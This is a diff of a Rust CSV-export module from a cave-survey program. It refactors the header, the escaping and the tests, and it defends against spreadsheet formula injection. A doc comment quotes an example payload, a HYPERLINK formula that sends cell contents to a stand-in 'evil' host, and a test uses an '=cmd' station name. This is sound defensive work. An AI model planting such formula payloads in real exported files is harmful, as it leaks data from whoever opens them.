@@ -1,51 +1,11 @@
-use anyhow::{Context, Result};
-use std::io::Write;
-use std::path::Path;
+//! The CSV document's shared pieces: the header, the escaping and the number
+//! format. The rows are read off the station graph by
+//! `survey::write_csv` (`survey/tabular.rs`).
 
-use super::atomic_write::write_atomic;
-use crate::models::Project;
-
-/// Export project data to CSV format
-pub fn export_csv(project: &Project, path: &Path) -> Result<()> {
-    write_atomic(path, |file| write_csv(project, file)).context("Failed to write CSV file")?;
-    tracing::info!(path = ?path, "Exported CSV");
-    Ok(())
-}
-
-fn write_csv(project: &Project, file: &mut impl Write) -> Result<()> {
-    // Write header
-    writeln!(
-        file,
-        "section_id,section_name,shot_id,length,azimuth_in,azimuth_out,depth_in,depth_out,left,right,up,down,kind,comment"
-    )?;
-
-    // Write shots
-    for section in &project.sections {
-        let section_name = section.name.as_deref().unwrap_or("");
-
-        for shot in &section.shots {
-            writeln!(
-                file,
-                "{},{},{},{:.2},{:.1},{:.1},{:.2},{:.2},{},{},{},{},{},{}",
-                section.id,
-                escape_csv(section_name),
-                shot.id,
-                shot.length,
-                shot.azimuth_in,
-                shot.azimuth_out,
-                shot.depth_in,
-                shot.depth_out,
-                format_optional(shot.left),
-                format_optional(shot.right),
-                format_optional(shot.up),
-                format_optional(shot.down),
-                shot.kind.label(),
-                escape_csv(shot.comment.as_deref().unwrap_or(""))
-            )?;
-        }
-    }
-    Ok(())
-}
+/// The CSV header. A shot is identified the way the user reads it: its line
+/// by name and its two stations by name (`from`, `to`) and by Station ID
+/// (`from_id`, `to_id`); the internal line and shot ids are not written.
+pub const CSV_HEADER: &str = "line,from,to,from_id,to_id,length,azimuth_in,azimuth_out,depth_in,depth_out,left,right,up,down,kind,comment";
 
 /// Escape a string for CSV, and defuse spreadsheet formula injection.
 ///
@@ -58,7 +18,7 @@ fn write_csv(project: &Project, file: &mut impl Write) -> Result<()> {
 /// 2. **Formula neutralisation.** Excel, LibreOffice and Sheets evaluate a cell
 ///    whose text begins with `=`, `+`, `-`, `@`, tab or CR - quoting does NOT
 ///    stop this, the formula is parsed after the CSV layer is stripped. The two
-///    fields that reach here (`section_name`, `shot.comment`) are attacker
+///    fields that reach here (`line_name`, `shot.comment`) are attacker
 ///    controlled: they come verbatim out of an imported `.tml` / `.dat` /
 ///    `.srv`, so a comment of `=HYPERLINK("http://evil/"&A1,"ok")` would run on
 ///    open. A leading apostrophe is the standard mitigation (OWASP).
@@ -66,7 +26,9 @@ fn write_csv(project: &Project, file: &mut impl Write) -> Result<()> {
 /// The `-` case is deliberately included even though it costs a cosmetic
 /// apostrophe on a legitimate comment like `-2m to the floor`: `-1+1` is a
 /// formula too, and there is no way to tell the two apart without guessing.
-fn escape_csv(s: &str) -> String {
+/// The station-name columns (`from`, `to`) go through it as well: a name is
+/// user text, and an imported one is file-controlled.
+pub(crate) fn escape_csv(s: &str) -> String {
     // Order matters: neutralise first, then quote, so the apostrophe is inside
     // the quotes rather than stranded outside them.
     let neutralised = if s.starts_with(['=', '+', '-', '@', '\t', '\r']) {
@@ -82,7 +44,7 @@ fn escape_csv(s: &str) -> String {
 }
 
 /// Format an optional f64 value
-fn format_optional(value: Option<f64>) -> String {
+pub(crate) fn format_optional(value: Option<f64>) -> String {
     value.map(|v| format!("{v:.2}")).unwrap_or_default()
 }
 
@@ -90,35 +52,34 @@ fn format_optional(value: Option<f64>) -> String {
 #[expect(clippy::unwrap_used)]
 mod tests {
     use super::*;
-    use crate::models::{SectionData, ShotData};
+    use crate::export::survey::test_helpers::{meta, Survey};
+    use crate::export::survey::{export_csv, write_csv};
+    use crate::models::ShotData;
     use tempfile::NamedTempFile;
+
+    fn one_shot() -> ShotData {
+        ShotData {
+            azimuth_in: 45.0,
+            azimuth_out: 225.0,
+            length: 10.0,
+            depth_in: 5.0,
+            depth_out: 6.0,
+            ..Default::default()
+        }
+    }
 
     #[test]
     fn test_export_csv() {
-        let mut project = Project::new("Test".to_string(), None);
-        project.add_section(SectionData {
-            name: Some("Main".to_string()),
-            surveyor: None,
-            date: None,
-            color: "#4ecdc4".to_string(),
-            direction: None,
-            quality: 1.0,
-            shots: vec![ShotData {
-                azimuth_in: 45.0,
-                azimuth_out: 225.0,
-                length: 10.0,
-                depth_in: 5.0,
-                depth_out: 6.0,
-                ..Default::default()
-            }],
-        });
+        let mut survey = Survey::new("Test");
+        survey.named("Main", "#4ecdc4", vec![one_shot()]);
+        let project = survey.build();
 
         let file = NamedTempFile::new().unwrap();
         let result = export_csv(&project, file.path());
         assert!(result.is_ok());
 
         let contents = std::fs::read_to_string(file.path()).unwrap();
-        assert!(contents.contains("section_id,section_name"));
+        assert!(contents.starts_with(CSV_HEADER));
         assert!(contents.contains("Main"));
         assert!(contents.contains("10.00"));
     }
@@ -134,7 +95,7 @@ mod tests {
 
     #[test]
     fn test_escape_csv_neutralises_spreadsheet_formulas() {
-        // A comment or section name comes verbatim out of an imported survey
+        // A comment or line name comes verbatim out of an imported survey
         // file, so it is attacker-controlled. Quoting alone does NOT stop a
         // formula - Excel parses the cell text after the CSV layer is stripped.
         assert_eq!(
@@ -208,45 +169,33 @@ mod tests {
 
     #[test]
     fn test_export_csv_empty_project() {
-        let project = Project::new("Empty".to_string(), None);
+        let project = Survey::new("Empty").build();
         let file = NamedTempFile::new().unwrap();
         let result = export_csv(&project, file.path());
         assert!(result.is_ok(), "empty project CSV export should succeed");
         let contents = std::fs::read_to_string(file.path()).unwrap();
         // Should have header row but no data rows
-        assert!(contents.contains("section_id,section_name"));
-        let lines: Vec<&str> = contents.lines().collect();
-        assert_eq!(lines.len(), 1, "only header row expected for empty project");
+        assert!(contents.starts_with(CSV_HEADER));
+        let rows: Vec<&str> = contents.lines().collect();
+        assert_eq!(rows.len(), 1, "only header row expected for empty project");
     }
 
     #[test]
-    fn test_export_csv_unicode_section_name() {
-        let mut project = Project::new("Unicode".to_string(), None);
-        project.add_section(SectionData {
-            name: Some("Grotte de l'Ours 🐻".to_string()),
-            surveyor: Some("José García".to_string()),
-            date: None,
-            color: "#ff0000".to_string(),
-            direction: None,
-            quality: 1.0,
-            shots: vec![ShotData {
-                azimuth_in: 45.0,
-                azimuth_out: 225.0,
-                length: 10.0,
-                depth_in: 5.0,
-                depth_out: 6.0,
-                ..Default::default()
-            }],
-        });
+    fn test_export_csv_unicode_line_name() {
+        let mut survey = Survey::new("Unicode");
+        let mut line = meta("Grotte de l'Ours 🐻", "#ff0000");
+        line.legacy_surveyor = Some("José García".to_string());
+        survey.line(line, vec![one_shot()]);
+        let project = survey.build();
 
         let file = NamedTempFile::new().unwrap();
         let result = export_csv(&project, file.path());
         assert!(result.is_ok());
         let contents = std::fs::read_to_string(file.path()).unwrap();
-        // CSV only exports section_name, not surveyor - verify Unicode section name
+        // CSV only exports line_name, not surveyor - verify Unicode line name
         assert!(
             contents.contains("Grotte de l'Ours"),
-            "Unicode section name should be in CSV"
+            "Unicode line name should be in CSV"
         );
     }
 
@@ -256,13 +205,13 @@ mod tests {
     }
 
     #[test]
-    fn test_export_csv_multiple_sections() {
-        let mut project = Project::new("Multi".to_string(), None);
+    fn test_export_csv_multiple_lines() {
+        let mut survey = Survey::new("Multi");
         for i in 0..3 {
-            project.add_section(SectionData {
-                name: Some(format!("Sec{i}")),
-                color: "#ff0000".to_string(),
-                shots: vec![ShotData {
+            survey.named(
+                &format!("Sec{i}"),
+                "#ff0000",
+                vec![ShotData {
                     azimuth_in: 0.0,
                     azimuth_out: 180.0,
                     length: f64::from(i + 1) * 5.0,
@@ -270,15 +219,32 @@ mod tests {
                     depth_out: 1.0,
                     ..Default::default()
                 }],
-                ..Default::default()
-            });
+            );
         }
+        let project = survey.build();
 
         let file = NamedTempFile::new().unwrap();
         let result = export_csv(&project, file.path());
         assert!(result.is_ok());
         let contents = std::fs::read_to_string(file.path()).unwrap();
-        let data_lines = contents.lines().skip(1).count();
-        assert_eq!(data_lines, 3, "should have one row per shot");
+        let data_rows = contents.lines().skip(1).count();
+        assert_eq!(data_rows, 3, "should have one row per shot");
+    }
+
+    /// A row names the shot the way the user reads it: line name, station
+    /// names, Station IDs - and escapes a hostile station name like any text.
+    #[test]
+    fn rows_carry_station_names_and_ids() {
+        let mut survey = Survey::new("Ids");
+        let line = survey.named("Main", "#ff0000", vec![ShotData::default(); 2]);
+        survey.rename((line, 1), "=cmd");
+        let project = survey.build();
+        let mut out = Vec::new();
+        write_csv(&project, &mut out).unwrap();
+        let text = String::from_utf8(out).unwrap();
+        let rows: Vec<&str> = text.lines().collect();
+        assert_eq!(rows[0], CSV_HEADER);
+        assert!(rows[1].starts_with("Main,0,'=cmd,0,1,"), "{}", rows[1]);
+        assert!(rows[2].starts_with("Main,'=cmd,2,1,2,"), "{}", rows[2]);
     }
 }
